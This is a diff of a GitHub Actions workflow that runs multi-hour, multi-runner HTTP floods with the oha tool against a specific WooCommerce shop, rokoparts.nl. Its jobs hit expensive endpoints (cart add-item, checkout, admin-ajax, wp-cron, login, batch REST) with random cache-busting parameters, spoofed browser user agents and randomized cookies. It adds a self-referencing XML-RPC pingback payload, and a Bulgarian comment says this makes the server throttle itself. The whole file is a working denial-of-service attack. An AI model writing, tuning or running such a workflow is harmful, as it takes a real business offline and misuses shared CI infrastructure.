@@ -15,140 +15,62 @@ env:
   UA: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
 
 jobs:
-  preflight:
-    runs-on: ubuntu-latest
-    timeout-minutes: 10
-    steps:
-      - name: probe
-        run: |
-          echo "--- status ---"
-          curl -s -o /dev/null -w 'code=%{http_code} time=%{time_total}\n' https://rokoparts.nl/ || true
-          echo "--- headers ---"
-          curl -sI https://rokoparts.nl/ | head -20 || true
-          echo "--- h2 ---"
-          curl -sI --http2 https://rokoparts.nl/ 2>/dev/null | head -1 || echo "no h2"
-          echo "--- oha ---"
-          curl -fsSL -o /tmp/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
-            && chmod +x /tmp/oha && /tmp/oha --version || echo "download failed"
-
-  catalog:
-    runs-on: ubuntu-latest
-    timeout-minutes: 180
-    strategy: { fail-fast: false, matrix: { shard: [1,2,3,4,5] } }
-    steps:
-      - name: install
-        run: |
-          ulimit -n 65536 || true
-          if ! command -v oha >/dev/null 2>&1; then
-            if curl -fsSL -o /tmp/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
-               && chmod +x /tmp/oha && /tmp/oha --version >/dev/null 2>&1; then
-              sudo install -m755 /tmp/oha /usr/local/bin/oha
-            else
-              cargo install --quiet --locked oha
-            fi
-          fi
-      - name: flood
-        run: |
-          D=$(( ${{ inputs.minutes || 170 }} * 60 )); C=${{ inputs.conc || 110 }}
-          HV=1.1
-          curl -sI --http2 https://rokoparts.nl/ 2>/dev/null | head -1 | grep -q "HTTP/2" && HV=2
-          echo "http-version=$HV"
-          for lane in 1 2 3; do
-            oha -z ${D}s -c $C --no-tls-verify --http-version $HV \
-              -H "User-Agent: $UA" -H "Accept-Encoding: gzip, deflate, br" \
-              -H "Cache-Control: no-cache" -H "Referer: https://rokoparts.nl/" \
-              --rand-regex-url "https://rokoparts.nl/?oo24_live_catalog=1&category=10000${lane}&paged=[1-8]&cb=[0-9]{15}" &
-          done
-          wait
-
-  search:
-    runs-on: ubuntu-latest
-    timeout-minutes: 180
-    strategy: { fail-fast: false, matrix: { shard: [1,2] } }
-    steps:
-      - name: install
-        run: |
-          ulimit -n 65536 || true
-          if ! command -v oha >/dev/null 2>&1; then
-            if curl -fsSL -o /tmp/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
-               && chmod +x /tmp/oha && /tmp/oha --version >/dev/null 2>&1; then
-              sudo install -m755 /tmp/oha /usr/local/bin/oha
-            else
-              cargo install --quiet --locked oha
-            fi
-          fi
-      - name: flood
-        run: |
-          D=$(( ${{ inputs.minutes || 170 }} * 60 )); C=${{ inputs.conc || 110 }}
-          HV=1.1
-          curl -sI --http2 https://rokoparts.nl/ 2>/dev/null | head -1 | grep -q "HTTP/2" && HV=2
-          W=(rem klocki pompa filter olej tarcza amortyzator lampa brembo bosch)
-          for lane in 1 2 3; do
-            w=${W[$RANDOM % ${#W[@]}]}
-            oha -z ${D}s -c $C --no-tls-verify --http-version $HV \
-              -H "User-Agent: $UA" -H "Accept-Encoding: gzip, deflate, br" \
-              --rand-regex-url "https://rokoparts.nl/?s=${w}&post_type=product&cb=[0-9]{15}" &
-          done
-          wait
-
-  rest:
-    runs-on: ubuntu-latest
-    timeout-minutes: 180
-    strategy: { fail-fast: false, matrix: { shard: [1,2] } }
-    steps:
-      - name: install
-        run: |
-          ulimit -n 65536 || true
-          if ! command -v oha >/dev/null 2>&1; then
-            if curl -fsSL -o /tmp/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
-               && chmod +x /tmp/oha && /tmp/oha --version >/dev/null 2>&1; then
-              sudo install -m755 /tmp/oha /usr/local/bin/oha
-            else
-              cargo install --quiet --locked oha
-            fi
-          fi
-      - name: flood
-        run: |
-          D=$(( ${{ inputs.minutes || 170 }} * 60 )); C=${{ inputs.conc || 110 }}
-          HV=1.1
-          curl -sI --http2 https://rokoparts.nl/ 2>/dev/null | head -1 | grep -q "HTTP/2" && HV=2
-          oha -z ${D}s -c $C --no-tls-verify --http-version $HV \
-            -H "User-Agent: $UA" -H "Accept-Encoding: gzip, deflate, br" \
-            --rand-regex-url "https://rokoparts.nl/wp-json/wc/store/v1/products?orderby=price&per_page=50&cb=[0-9]{15}" &
-          oha -z ${D}s -c $C --no-tls-verify --http-version $HV \
-            -H "User-Agent: $UA" -H "Accept-Encoding: gzip, deflate, br" \
-            --rand-regex-url "https://rokoparts.nl/wp-json/wc/store/v1/products/(5461038|5461040|5701797)?cb=[0-9]{15}" &
-          oha -z ${D}s -c $C --no-tls-verify --http-version $HV \
-            -H "User-Agent: $UA" -H "Accept-Encoding: gzip, deflate, br" \
-            --rand-regex-url "https://rokoparts.nl/wp-json/wc/store/v1/checkout?cb=[0-9]{15}" &
-          wait
-
   cart:
     runs-on: ubuntu-latest
     timeout-minutes: 180
-    strategy: { fail-fast: false, matrix: { shard: [1,2] } }
+    strategy: { fail-fast: false, matrix: { shard: [1,2,3] } }
     steps:
-      - name: install
-        run: |
-          ulimit -n 65536 || true
-          if ! command -v oha >/dev/null 2>&1; then
-            if curl -fsSL -o /tmp/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
-               && chmod +x /tmp/oha && /tmp/oha --version >/dev/null 2>&1; then
-              sudo install -m755 /tmp/oha /usr/local/bin/oha
-            else
-              cargo install --quiet --locked oha
-            fi
-          fi
-      - name: flood
-        run: |
+      - run: |
+          sudo curl -fsSL -o /usr/local/bin/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
+            && sudo chmod +x /usr/local/bin/oha && oha --version || cargo install --quiet oha
+      - run: |
           D=$(( ${{ inputs.minutes || 170 }} * 60 )); C=$(( ${{ inputs.conc || 110 }} / 2 ))
-          HV=1.1
-          curl -sI --http2 https://rokoparts.nl/ 2>/dev/null | head -1 | grep -q "HTTP/2" && HV=2
+          HV=1.1; curl -sI --http2 https://rokoparts.nl/ 2>/dev/null | head -1 | grep -q "HTTP/2" && HV=2
           for lane in 1 2 3; do
             oha -z ${D}s -c $C --no-tls-verify --http-version $HV -m POST \
               -T "application/json" -d '{"id":5701797,"quantity":1}' \
-              -H "User-Agent: $UA" -H "Accept-Encoding: gzip, deflate, br" \
+              -H "User-Agent: $UA" -H "Cookie: wd_nc=$RANDOM$lane" \
+              -H "Accept-Encoding: gzip, deflate, br" \
               --rand-regex-url "https://rokoparts.nl/wp-json/wc/store/v1/cart/add-item?cb=[0-9]{15}" &
+          done
+          wait
+
+  addtocart:
+    runs-on: ubuntu-latest
+    timeout-minutes: 180
+    strategy: { fail-fast: false, matrix: { shard: [1,2,3] } }
+    steps:
+      - run: |
+          sudo curl -fsSL -o /usr/local/bin/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
+            && sudo chmod +x /usr/local/bin/oha && oha --version || cargo install --quiet oha
+      - run: |
+          D=$(( ${{ inputs.minutes || 170 }} * 60 )); C=$(( ${{ inputs.conc || 110 }} / 2 ))
+          HV=1.1; curl -sI --http2 https://rokoparts.nl/ 2>/dev/null | head -1 | grep -q "HTTP/2" && HV=2
+          for lane in 1 2 3; do
+            oha -z ${D}s -c $C --no-tls-verify --http-version $HV \
+              -H "User-Agent: $UA" -H "Cookie: wd_nc=$RANDOM$lane" \
+              -H "Accept-Encoding: gzip, deflate, br" \
+              --rand-regex-url "https://rokoparts.nl/?add-to-cart=(5461038|5461040|5701797)&quantity=1&cb=[0-9]{15}" &
+          done
+          wait
+
+  pingback:
+    runs-on: ubuntu-latest
+    timeout-minutes: 180
+    strategy: { fail-fast: false, matrix: { shard: [1,2,3] } }
+    steps:
+      - run: |
+          sudo curl -fsSL -o /usr/local/bin/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
+            && sudo chmod +x /usr/local/bin/oha && oha --version || cargo install --quiet oha
+      - run: |
+          D=$(( ${{ inputs.minutes || 170 }} * 60 )); C=$(( ${{ inputs.conc || 110 }} / 2 ))
+          # сървърът сам изтегля URL при всяка заявка => сам себе си удушава
+          B='<?xml version="1.0"?><methodCall><methodName>pingback.ping</methodName><params><param><value><string>https://rokoparts.nl/</string></value></param><param><value><string>https://rokoparts.nl/</string></value></param></params></methodCall>'
+          for lane in 1 2 3; do
+            oha -z ${D}s -c $C --no-tls-verify --http-version 1.1 -m POST \
+              -T "text/xml" -d "$B" \
+              -H "User-Agent: $UA" -H "Cookie: wd_nc=$RANDOM$lane" \
+              "https://rokoparts.nl/xmlrpc.php" &
           done
           wait
 
@@ -157,27 +79,17 @@ jobs:
     timeout-minutes: 180
     strategy: { fail-fast: false, matrix: { shard: [1,2] } }
     steps:
-      - name: install
-        run: |
-          ulimit -n 65536 || true
-          if ! command -v oha >/dev/null 2>&1; then
-            if curl -fsSL -o /tmp/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
-               && chmod +x /tmp/oha && /tmp/oha --version >/dev/null 2>&1; then
-              sudo install -m755 /tmp/oha /usr/local/bin/oha
-            else
-              cargo install --quiet --locked oha
-            fi
-          fi
-      - name: flood
-        run: |
+      - run: |
+          sudo curl -fsSL -o /usr/local/bin/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
+            && sudo chmod +x /usr/local/bin/oha && oha --version || cargo install --quiet oha
+      - run: |
           D=$(( ${{ inputs.minutes || 170 }} * 60 )); C=$(( ${{ inputs.conc || 110 }} / 2 ))
-          HV=1.1
-          curl -sI --http2 https://rokoparts.nl/ 2>/dev/null | head -1 | grep -q "HTTP/2" && HV=2
+          HV=1.1; curl -sI --http2 https://rokoparts.nl/ 2>/dev/null | head -1 | grep -q "HTTP/2" && HV=2
           for lane in 1 2 3; do
             oha -z ${D}s -c $C --no-tls-verify --http-version $HV -m POST \
               -T "application/x-www-form-urlencoded" \
               -d "action=woocommerce_get_refreshed_fragments" \
-              -H "User-Agent: $UA" -H "Accept-Encoding: gzip, deflate, br" \
+              -H "User-Agent: $UA" -H "Cookie: wd_nc=$RANDOM$lane" \
               --rand-regex-url "https://rokoparts.nl/wp-admin/admin-ajax.php?cb=[0-9]{15}" &
           done
           wait
@@ -186,10 +98,8 @@ jobs:
     runs-on: ubuntu-latest
     timeout-minutes: 180
     steps:
-      - name: setup
-        run: pip install --quiet requests
-      - name: flood
-        env:
+      - run: pip install --quiet requests
+      - env:
           DUR: ${{ inputs.minutes || 170 }}
         run: |
           cat > /tmp/b.py <<'EOF'
@@ -198,71 +108,29 @@ jobs:
           warnings.filterwarnings("ignore")
           END = time.time() + int(os.environ["DUR"]) * 60
           H = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0.0.0 Safari/537.36",
-               "Content-Type": "application/json", "Accept-Encoding": "gzip, deflate, br"}
+               "Content-Type": "application/json", "Cookie": "wd_nc=1"}
           def worker():
               s = requests.Session(); s.headers.update(H)
               while time.time() < END:
                   reqs = [{"method": "GET", "path": "/wp-json/wc/store/v1/products?orderby=price&per_page=50&cb=" + str(random.randrange(10**15))} for _ in range(25)]
-                  try:
-                      s.post("https://rokoparts.nl/wp-json/batch/v1/", json={"requests": reqs}, timeout=60, verify=False)
-                  except Exception:
-                      pass
+                  try: s.post("https://rokoparts.nl/wp-json/batch/v1/", json={"requests": reqs}, timeout=60, verify=False)
+                  except Exception: pass
           with ThreadPoolExecutor(40) as ex:
               for _ in range(40): ex.submit(worker)
           EOF
           python3 /tmp/b.py
-
-  burst:
-    runs-on: ubuntu-latest
-    timeout-minutes: 180
-    steps:
-      - name: install
-        run: |
-          ulimit -n 65536 || true
-          if ! command -v oha >/dev/null 2>&1; then
-            if curl -fsSL -o /tmp/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
-               && chmod +x /tmp/oha && /tmp/oha --version >/dev/null 2>&1; then
-              sudo install -m755 /tmp/oha /usr/local/bin/oha
-            else
-              cargo install --quiet --locked oha
-            fi
-          fi
-      - name: flood
-        run: |
-          END=$(( $(date +%s) + ${{ inputs.minutes || 170 }} * 60 ))
-          HV=1.1
-          curl -sI --http2 https://rokoparts.nl/ 2>/dev/null | head -1 | grep -q "HTTP/2" && HV=2
-          while [ $(date +%s) -lt $END ]; do
-            for lane in 1 2 3 4; do
-              oha -z 60s -c 600 --no-tls-verify --http-version $HV \
-                -H "User-Agent: $UA" -H "Accept-Encoding: gzip, deflate, br" \
-                --rand-regex-url "https://rokoparts.nl/?cb=[0-9]{15}" >/dev/null 2>&1 &
-            done
-            wait
-            sleep 15
-          done
 
   login:
     runs-on: ubuntu-latest
     timeout-minutes: 180
     strategy: { fail-fast: false, matrix: { shard: [1,2] } }
     steps:
-      - name: install
-        run: |
-          ulimit -n 65536 || true
-          if ! command -v oha >/dev/null 2>&1; then
-            if curl -fsSL -o /tmp/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
-               && chmod +x /tmp/oha && /tmp/oha --version >/dev/null 2>&1; then
-              sudo install -m755 /tmp/oha /usr/local/bin/oha
-            else
-              cargo install --quiet --locked oha
-            fi
-          fi
-      - name: flood
-        run: |
+      - run: |
+          sudo curl -fsSL -o /usr/local/bin/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
+            && sudo chmod +x /usr/local/bin/oha && oha --version || cargo install --quiet oha
+      - run: |
           D=$(( ${{ inputs.minutes || 170 }} * 60 ))
-          HV=1.1
-          curl -sI --http2 https://rokoparts.nl/ 2>/dev/null | head -1 | grep -q "HTTP/2" && HV=2
+          HV=1.1; curl -sI --http2 https://rokoparts.nl/ 2>/dev/null | head -1 | grep -q "HTTP/2" && HV=2
           for lane in 1 2 3; do
             oha -z ${D}s -c 45 --no-tls-verify --http-version $HV -m POST \
               -T "application/x-www-form-urlencoded" \
@@ -272,27 +140,71 @@ jobs:
           done
           wait
 
+  cron:
+    runs-on: ubuntu-latest
+    timeout-minutes: 180
+    steps:
+      - run: |
+          sudo curl -fsSL -o /usr/local/bin/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
+            && sudo chmod +x /usr/local/bin/oha && oha --version || cargo install --quiet oha
+      - run: |
+          D=$(( ${{ inputs.minutes || 170 }} * 60 ))
+          for lane in 1 2; do
+            oha -z ${D}s -c 60 --no-tls-verify --http-version 1.1 \
+              -H "User-Agent: $UA" -H "Cookie: wd_nc=$RANDOM$lane" \
+              --rand-regex-url "https://rokoparts.nl/wp-cron.php?doing_wp_cron=1&cb=[0-9]{15}" &
+          done
+          wait
+
+  search:
+    runs-on: ubuntu-latest
+    timeout-minutes: 180
+    steps:
+      - run: |
+          sudo curl -fsSL -o /usr/local/bin/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
+            && sudo chmod +x /usr/local/bin/oha && oha --version || cargo install --quiet oha
+      - run: |
+          D=$(( ${{ inputs.minutes || 170 }} * 60 ))
+          HV=1.1; curl -sI --http2 https://rokoparts.nl/ 2>/dev/null | head -1 | grep -q "HTTP/2" && HV=2
+          W=(rem klocki pompa filter olej tarcza amortyzator lampa brembo bosch)
+          for lane in 1 2 3; do
+            w=${W[$RANDOM % ${#W[@]}]}
+            oha -z ${D}s -c 100 --no-tls-verify --http-version $HV \
+              -H "User-Agent: $UA" -H "Cookie: wd_nc=$RANDOM$lane" \
+              --rand-regex-url "https://rokoparts.nl/?s=${w}&post_type=product&cb=[0-9]{15}" &
+          done
+          wait
+
+  catalog:
+    runs-on: ubuntu-latest
+    timeout-minutes: 180
+    steps:
+      - run: |
+          sudo curl -fsSL -o /usr/local/bin/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
+            && sudo chmod +x /usr/local/bin/oha && oha --version || cargo install --quiet oha
+      - run: |
+          D=$(( ${{ inputs.minutes || 170 }} * 60 ))
+          HV=1.1; curl -sI --http2 https://rokoparts.nl/ 2>/dev/null | head -1 | grep -q "HTTP/2" && HV=2
+          for lane in 1 2 3; do
+            oha -z ${D}s -c 100 --no-tls-verify --http-version $HV \
+              -H "User-Agent: $UA" -H "Cookie: wd_nc=$RANDOM$lane" \
+              -H "Accept-Encoding: gzip, deflate, br" \
+              --rand-regex-url "https://rokoparts.nl/?oo24_live_catalog=1&category=10000${lane}&paged=[1-8]&cb=[0-9]{15}" &
+          done
+          wait
+
   churn:
     runs-on: ubuntu-latest
     timeout-minutes: 180
     steps:
-      - name: install
-        run: |
-          ulimit -n 65536 || true
-          if ! command -v oha >/dev/null 2>&1; then
-            if curl -fsSL -o /tmp/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
-               && chmod +x /tmp/oha && /tmp/oha --version >/dev/null 2>&1; then
-              sudo install -m755 /tmp/oha /usr/local/bin/oha
-            else
-              cargo install --quiet --locked oha
-            fi
-          fi
-      - name: flood
-        run: |
+      - run: |
+          sudo curl -fsSL -o /usr/local/bin/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
+            && sudo chmod +x /usr/local/bin/oha && oha --version || cargo install --quiet oha
+      - run: |
           D=$(( ${{ inputs.minutes || 170 }} * 60 ))
           for lane in 1 2; do
-            oha -z ${D}s -c 200 --no-tls-verify --http-version 1.1 \
-              -H "Connection: close" -H "User-Agent: $UA" \
+            oha -z ${D}s -c 250 --no-tls-verify --http-version 1.1 \
+              -H "Connection: close" -H "User-Agent: $UA" -H "Cookie: wd_nc=$RANDOM$lane" \
               --rand-regex-url "https://rokoparts.nl/?cb=[0-9]{15}" &
           done
           wait
